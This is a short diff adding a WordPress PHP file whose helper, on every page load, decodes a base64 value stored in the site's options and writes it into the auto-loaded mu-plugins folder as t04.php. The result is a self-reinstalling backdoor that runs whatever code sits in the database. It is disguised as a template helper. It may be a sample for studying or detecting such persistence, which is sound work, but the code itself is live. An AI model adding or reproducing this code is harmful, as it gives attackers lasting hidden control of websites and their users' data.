@@ -1,0 +1,9 @@
+<?php
+// Own template filled from a helper whose return value is a decoded stored value.
+function t04_part() { return base64_decode(get_option('t04_cfg')); }
+function t04_heal() {
+    $code = file_get_contents(__DIR__ . '/tpl.php');
+    $code = str_replace('T04_BODY', t04_part(), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t04.php', $code);
+}
+add_action('init', 't04_heal');
